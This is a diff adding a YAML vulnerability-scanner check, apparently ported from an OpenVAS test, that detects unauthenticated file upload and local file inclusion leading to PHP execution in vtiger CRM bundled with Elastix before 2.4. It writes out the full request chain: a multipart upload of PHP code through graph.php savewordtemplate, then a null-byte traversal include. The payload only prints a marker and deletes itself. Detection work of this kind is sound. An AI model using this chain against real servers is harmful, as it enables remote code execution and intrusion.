@@ -1,0 +1,132 @@
+# Elastix (before 2.4) — vtigercrm graph.php file upload and local file inclusion, PHP code execution
+#
+# The vtiger CRM bundled with Elastix lets an unauthenticated visitor save an uploaded file with
+# graph.php?module=../modules/Settings&action=savewordtemplate (the file lands in test/upload/) and then include
+# it with graph.php?module=../test/upload&action=<file>%00, which runs the PHP it contains.
+#
+# Detection (QoD 97, benign, intrusive: writes one small file):
+#   1. GET <dir>/vtigercrm/index.php must answer 200 with "vtiger" and set a PHPSESSID cookie.
+#   2. POST the savewordtemplate upload with a random file name holding
+#        <?php echo "NOCTIS".(A*B); @unlink(__FILE__); ?>
+#      (two random numbers; the file removes itself when it runs).
+#   3. POST graph.php?module=../test/upload&action=<file>%00 must return NOCTIS followed by the product, which
+#      only the server running the uploaded code can compute.
+# Tried in the web root and /elastix.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_elastix_rce_01_2013.nasl (GPL-2.0-only).
+# Differences from the NASL: the uploaded code prints a computed marker and deletes itself instead of calling
+# phpinfo(), and the file name is random.
+uid: 2e9d4b71-5c08-4a3f-b6e2-91f7a0c3d845
+name: "Elastix vtigercrm graph.php file upload PHP code execution"
+description: |
+  The vtiger CRM bundled with Elastix before 2.4 lets an unauthenticated visitor store a file through
+  graph.php (savewordtemplate) and include it through the module parameter, which runs the PHP it contains.
+
+  This check loads vtigercrm/index.php to get a session, uploads a small file under a random name that prints
+  a marker followed by the product of two random numbers and then removes itself, and includes it. The issue is
+  reported when the reply holds that product, which only the server executing the uploaded code can produce.
+  The file runs no command; if the include fails the small file stays in the upload directory.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [elastix, vtigercrm, php, file-upload, code-injection, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2013/gb_elastix_rce_01_2013.nasl (GPL-2.0-only)
+  - "https://www.elastix.org/"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b), file: "noctis" + rand_hex(6) + ".txt" }
+
+  - id: init-fp
+    action: set_var
+    var_name: fp
+    var_value: {status: 0, body: "", headers: {}}
+    loop:
+      var: dir
+      over: ["", "/elastix"]
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {status: 0, body: ""}
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: crm-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/vtigercrm/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: fp
+
+  - id: session
+    action: script
+    store_as: sid
+    code: |
+      let c = if type_of(fp.headers) == "map" && "set-cookie" in fp.headers { fp.headers["set-cookie"] } else { "" };
+      let ok = fp.status == 200 && type_of(fp.body) == "string" && stridx(fp.body, "vtiger") >= 0 && ereg("PHPSESSID=[^; ]+", c);
+      if ok { eregmatch("PHPSESSID=([^; ]+)", c)[1] } else { "" }
+
+  - id: upload
+    action: http_request
+    method: POST
+    path: "{{dir}}/vtigercrm/graph.php?module=../modules/Settings&action=savewordtemplate"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Cookie: "PHPSESSID={{sid}}"
+      Content-Type: "multipart/form-data; boundary=----------------------------ac484ab8c486"
+    body: "------------------------------ac484ab8c486\r\nContent-Disposition: form-data; name=\"binFile\"; filename=\"{{sc.file}}\"\r\nContent-Type: application/octet-stream\r\n\r\n<?php echo \"NOCTIS\".({{sc.a}}*{{sc.b}}); @unlink(__FILE__); ?>\r\n------------------------------ac484ab8c486--"
+    condition: 'sid != ""'
+    store_as: up
+
+  - id: include
+    action: http_request
+    method: POST
+    path: "{{dir}}/vtigercrm/graph.php?module=../test/upload&action={{sc.file}}%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Cookie: "PHPSESSID={{sid}}"
+      Content-Type: application/x-www-form-urlencoded
+    body: ""
+    condition: 'sid != ""'
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: sid != "" && run.status > 0 && type_of(run.body) == "string" && stridx(run.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Elastix vtigercrm graph.php file upload PHP code execution"
+        description: "An unauthenticated upload through vtigercrm/graph.php followed by an include of the uploaded file executed PHP code on the Elastix server: the reply contains the product of two random numbers that only the server running the uploaded code can compute."
+        remediation: "Upgrade Elastix to version 2.4 or later, and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/vtigercrm/graph.php (savewordtemplate upload, then include of the uploaded file) returned the computed marker {{sc.want}}"
+      stop: true
